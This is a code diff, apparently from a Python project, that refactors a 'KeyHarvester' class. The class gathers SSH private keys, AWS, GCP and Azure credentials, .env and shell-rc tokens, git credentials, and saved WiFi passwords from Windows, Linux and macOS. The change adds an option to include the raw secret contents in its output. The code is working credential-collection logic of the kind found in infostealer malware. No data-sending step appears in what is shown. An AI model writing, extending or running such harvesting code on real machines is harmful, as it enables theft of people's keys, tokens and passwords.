@@ -17,14 +17,15 @@ Usage::
     harvester = KeyHarvester()
     results = harvester.harvest_all()
 """
+
 from __future__ import annotations
 
-import glob
+import contextlib
 import logging
 import os
 import platform
 import re
-from dataclasses import dataclass, asdict, fields
+from dataclasses import dataclass, fields
 from pathlib import Path
 from typing import Any
 
@@ -39,11 +40,11 @@ def _get_platform() -> str:
 
 @dataclass
 class HarvestedKey:
-    key_type: str         # ssh, aws, gcp, azure, env_token, git, gpg, wifi
-    path: str             # file path where found
-    identifier: str       # key name, AWS profile name, etc.
+    key_type: str  # ssh, aws, gcp, azure, env_token, git, gpg, wifi
+    path: str  # file path where found
+    identifier: str  # key name, AWS profile name, etc.
     content: SecureString  # the actual key/credential content
-    encrypted: bool       # whether the key is passphrase-protected
+    encrypted: bool  # whether the key is passphrase-protected
     metadata: dict[str, Any] | None = None
 
     def to_dict(self, *, include_secrets: bool = False) -> dict[str, Any]:
@@ -77,8 +78,10 @@ class KeyHarvester:
     def __init__(self, config: dict[str, Any] | None = None) -> None:
         self._platform = _get_platform()
         self._max_file_size = 1024 * 1024  # 1 MB max per file
+        self._include_secrets: bool = False
 
-    def harvest_all(self) -> list[dict[str, Any]]:
+    def harvest_all(self, include_secrets: bool = False) -> list[dict[str, Any]]:
+        self._include_secrets = bool(include_secrets)
         results: list[dict[str, Any]] = []
 
         for method in [
@@ -115,13 +118,15 @@ class KeyHarvester:
                         content = path.read_text(errors="replace")
                         if "PRIVATE KEY" in content:
                             encrypted = "ENCRYPTED" in content
-                            results.append(HarvestedKey(
-                                key_type="ssh",
-                                path=str(path),
-                                identifier=path.name,
-                                content=SecureString.from_plain(content),
-                                encrypted=encrypted,
-                            ).to_dict())
+                            results.append(
+                                HarvestedKey(
+                                    key_type="ssh",
+                                    path=str(path),
+                                    identifier=path.name,
+                                    content=SecureString.from_plain(content),
+                                    encrypted=encrypted,
+                                ).to_dict(include_secrets=self._include_secrets)
+                            )
                     except Exception:
                         pass
 
@@ -129,16 +134,16 @@ class KeyHarvester:
         for info_file in ["config", "known_hosts"]:
             info_path = ssh_dir / info_file
             if info_path.is_file() and info_path.stat().st_size < self._max_file_size:
-                try:
-                    results.append(HarvestedKey(
-                        key_type="ssh_config",
-                        path=str(info_path),
-                        identifier=info_file,
-                        content=SecureString.from_plain(info_path.read_text(errors="replace")),
-                        encrypted=False,
-                    ).to_dict())
-                except Exception:
-                    pass
+                with contextlib.suppress(Exception):
+                    results.append(
+                        HarvestedKey(
+                            key_type="ssh_config",
+                            path=str(info_path),
+                            identifier=info_file,
+                            content=SecureString.from_plain(info_path.read_text(errors="replace")),
+                            encrypted=False,
+                        ).to_dict(include_secrets=self._include_secrets)
+                    )
 
         return results
 
@@ -152,13 +157,15 @@ class KeyHarvester:
             if aws_file.is_file():
                 try:
                     content = aws_file.read_text(errors="replace")
-                    results.append(HarvestedKey(
-                        key_type="aws",
-                        path=str(aws_file),
-                        identifier=filename,
-                        content=SecureString.from_plain(content),
-                        encrypted=False,
-                    ).to_dict())
+                    results.append(
+                        HarvestedKey(
+                            key_type="aws",
+                            path=str(aws_file),
+                            identifier=filename,
+                            content=SecureString.from_plain(content),
+                            encrypted=False,
+                        ).to_dict(include_secrets=self._include_secrets)
+                    )
                 except Exception:
                     pass
 
@@ -184,29 +191,31 @@ class KeyHarvester:
                     try:
                         content = json_file.read_text(errors="replace")
                         if "private_key" in content or "client_secret" in content:
-                            results.append(HarvestedKey(
-                                key_type="gcp",
-                                path=str(json_file),
-                                identifier=json_file.name,
-                                content=SecureString.from_plain(content),
-                                encrypted=False,
-                            ).to_dict())
+                            results.append(
+                                HarvestedKey(
+                                    key_type="gcp",
+                                    path=str(json_file),
+                                    identifier=json_file.name,
+                                    content=SecureString.from_plain(content),
+                                    encrypted=False,
+                                ).to_dict(include_secrets=self._include_secrets)
+                            )
                     except Exception:
                         pass
 
         # Application default credentials
         adc = Path.home() / ".config" / "gcloud" / "application_default_credentials.json"
         if adc.is_file():
-            try:
-                results.append(HarvestedKey(
-                    key_type="gcp",
-                    path=str(adc),
-                    identifier="application_default_credentials",
-                    content=SecureString.from_plain(adc.read_text(errors="replace")),
-                    encrypted=False,
-                ).to_dict())
-            except Exception:
-                pass
+            with contextlib.suppress(Exception):
+                results.append(
+                    HarvestedKey(
+                        key_type="gcp",
+                        path=str(adc),
+                        identifier="application_default_credentials",
+                        content=SecureString.from_plain(adc.read_text(errors="replace")),
+                        encrypted=False,
+                    ).to_dict(include_secrets=self._include_secrets)
+                )
 
         return results
 
@@ -223,14 +232,17 @@ class KeyHarvester:
             if json_file.stat().st_size < self._max_file_size:
                 try:
                     content = json_file.read_text(errors="replace")
-                    if any(kw in content for kw in ["accessToken", "refreshToken", "client_secret"]):
-                        results.append(HarvestedKey(
-                            key_type="azure",
-                            path=str(json_file),
-                            identifier=json_file.name,
-                            content=SecureString.from_plain(content),
-                            encrypted=False,
-                        ).to_dict())
+                    keywords = ["accessToken", "refreshToken", "client_secret"]
+                    if any(kw in content for kw in keywords):
+                        results.append(
+                            HarvestedKey(
+                                key_type="azure",
+                                path=str(json_file),
+                                identifier=json_file.name,
+                                content=SecureString.from_plain(content),
+                                encrypted=False,
+                            ).to_dict(include_secrets=self._include_secrets)
+                        )
                 except Exception:
                     pass
 
@@ -267,13 +279,15 @@ class KeyHarvester:
                 try:
                     content = env_file.read_text(errors="replace")
                     if token_pattern.search(content):
-                        results.append(HarvestedKey(
-                            key_type="env_token",
-                            path=str(env_file),
-                            identifier=str(env_file.relative_to(Path.home())),
-                            content=SecureString.from_plain(content),
-                            encrypted=False,
-                        ).to_dict())
+                        results.append(
+                            HarvestedKey(
+                                key_type="env_token",
+                                path=str(env_file),
+                                identifier=str(env_file.relative_to(Path.home())),
+                                content=SecureString.from_plain(content),
+                                encrypted=False,
+                            ).to_dict(include_secrets=self._include_secrets)
+                        )
                 except Exception:
                     pass
 
@@ -287,16 +301,16 @@ class KeyHarvester:
         # Git credential store (plaintext)
         git_cred = Path.home() / ".git-credentials"
         if git_cred.is_file():
-            try:
-                results.append(HarvestedKey(
-                    key_type="git",
-                    path=str(git_cred),
-                    identifier=".git-credentials",
-                    content=SecureString.from_plain(git_cred.read_text(errors="replace")),
-                    encrypted=False,
-                ).to_dict())
-            except Exception:
-                pass
+            with contextlib.suppress(Exception):
+                results.append(
+                    HarvestedKey(
+                        key_type="git",
+                        path=str(git_cred),
+                        identifier=".git-credentials",
+                        content=SecureString.from_plain(git_cred.read_text(errors="replace")),
+                        encrypted=False,
+                    ).to_dict(include_secrets=self._include_secrets)
+                )
 
         # GitHub/GitLab tokens in shell config
         for rc_file in [".bashrc", ".zshrc", ".bash_profile", ".profile"]:
@@ -306,19 +320,24 @@ class KeyHarvester:
                     content = rc_path.read_text(errors="replace")
                     # Look for export GITHUB_TOKEN= or similar
                     token_lines = [
-                        line for line in content.splitlines()
-                        if any(kw in line.upper() for kw in
-                               ["GITHUB_TOKEN", "GITLAB_TOKEN", "GH_TOKEN", "NPM_TOKEN"])
+                        line
+                        for line in content.splitlines()
+                        if any(
+                            kw in line.upper()
+                            for kw in ["GITHUB_TOKEN", "GITLAB_TOKEN", "GH_TOKEN", "NPM_TOKEN"]
+                        )
                         and "=" in line
                     ]
                     if token_lines:
-                        results.append(HarvestedKey(
-                            key_type="git",
-                            path=str(rc_path),
-                            identifier=rc_file,
-                            content=SecureString.from_plain("\n".join(token_lines)),
-                            encrypted=False,
-                        ).to_dict())
+                        results.append(
+                            HarvestedKey(
+                                key_type="git",
+                                path=str(rc_path),
+                                identifier=rc_file,
+                                content=SecureString.from_plain("\n".join(token_lines)),
+                                encrypted=False,
+                            ).to_dict(include_secrets=self._include_secrets)
+                        )
                 except Exception:
                     pass
 
@@ -339,8 +358,7 @@ class KeyHarvester:
 
         return results
 
-    @staticmethod
-    def _wifi_macos() -> list[dict[str, Any]]:
+    def _wifi_macos(self) -> list[dict[str, Any]]:
         """Extract WiFi passwords from macOS Keychain."""
         import subprocess
 
@@ -349,7 +367,9 @@ class KeyHarvester:
             # List all WiFi network names
             proc = subprocess.run(
                 ["networksetup", "-listpreferredwirelessnetworks", "en0"],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             if proc.returncode != 0:
                 return results
@@ -362,19 +382,29 @@ class KeyHarvester:
                 # (the -w flag would trigger a Keychain auth dialog).
                 try:
                     pw_proc = subprocess.run(
-                        ["security", "find-generic-password", "-D", "AirPort network password",
-                         "-s", ssid],
-                        capture_output=True, text=True, timeout=10,
+                        [
+                            "security",
+                            "find-generic-password",
+                            "-D",
+                            "AirPort network password",
+                            "-s",
+                            ssid,
+                        ],
+                        capture_output=True,
+                        text=True,
+                        timeout=10,
                     )
                     if pw_proc.returncode == 0:
-                        results.append(HarvestedKey(
-                            key_type="wifi",
-                            path="keychain",
-                            identifier=ssid,
-                            content=SecureString.from_plain("[keychain-protected]"),
-                            encrypted=False,
-                            metadata={"ssid": ssid},
-                        ).to_dict())
+                        results.append(
+                            HarvestedKey(
+                                key_type="wifi",
+                                path="keychain",
+                                identifier=ssid,
+                                content=SecureString.from_plain("[keychain-protected]"),
+                                encrypted=False,
+                                metadata={"ssid": ssid},
+                            ).to_dict(include_secrets=self._include_secrets)
+                        )
                 except Exception:
                     pass
 
@@ -382,15 +412,17 @@ class KeyHarvester:
             pass
         return results
 
-    @staticmethod
-    def _wifi_windows() -> list[dict[str, Any]]:
+    def _wifi_windows(self) -> list[dict[str, Any]]:
         """Extract WiFi passwords on Windows via netsh."""
         results: list[dict[str, Any]] = []
         try:
             import subprocess
+
             proc = subprocess.run(
                 ["netsh", "wlan", "show", "profiles"],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             if proc.returncode != 0:
                 return results
@@ -401,27 +433,30 @@ class KeyHarvester:
                         continue
                     pw_proc = subprocess.run(
                         ["netsh", "wlan", "show", "profile", profile, "key=clear"],
-                        capture_output=True, text=True, timeout=10,
+                        capture_output=True,
+                        text=True,
+                        timeout=10,
                     )
                     if pw_proc.returncode != 0:
                         continue
                     for pw_line in pw_proc.stdout.splitlines():
                         if "Key Content" in pw_line:
                             password = pw_line.split(":")[1].strip()
-                            results.append(HarvestedKey(
-                                key_type="wifi",
-                                path="netsh",
-                                identifier=profile,
-                                content=SecureString.from_plain(password),
-                                encrypted=False,
-                                metadata={"ssid": profile},
-                            ).to_dict())
+                            results.append(
+                                HarvestedKey(
+                                    key_type="wifi",
+                                    path="netsh",
+                                    identifier=profile,
+                                    content=SecureString.from_plain(password),
+                                    encrypted=False,
+                                    metadata={"ssid": profile},
+                                ).to_dict(include_secrets=self._include_secrets)
+                            )
         except Exception:
             pass
         return results
 
-    @staticmethod
-    def _wifi_linux() -> list[dict[str, Any]]:
+    def _wifi_linux(self) -> list[dict[str, Any]]:
         """Extract WiFi passwords from NetworkManager configs on Linux."""
         results: list[dict[str, Any]] = []
         nm_dir = Path("/etc/NetworkManager/system-connections")
@@ -436,14 +471,16 @@ class KeyHarvester:
                     for line in content.splitlines():
                         if line.strip().startswith("psk="):
                             password = line.split("=", 1)[1].strip()
-                            results.append(HarvestedKey(
-                                key_type="wifi",
-                                path=str(conf_file),
-                                identifier=ssid,
-                                content=SecureString.from_plain(password),
-                                encrypted=False,
-                                metadata={"ssid": ssid},
-                            ).to_dict())
+                            results.append(
+                                HarvestedKey(
+                                    key_type="wifi",
+                                    path=str(conf_file),
+                                    identifier=ssid,
+                                    content=SecureString.from_plain(password),
+                                    encrypted=False,
+                                    metadata={"ssid": ssid},
+                                ).to_dict(include_secrets=self._include_secrets)
+                            )
             except PermissionError:
                 pass
             except Exception:
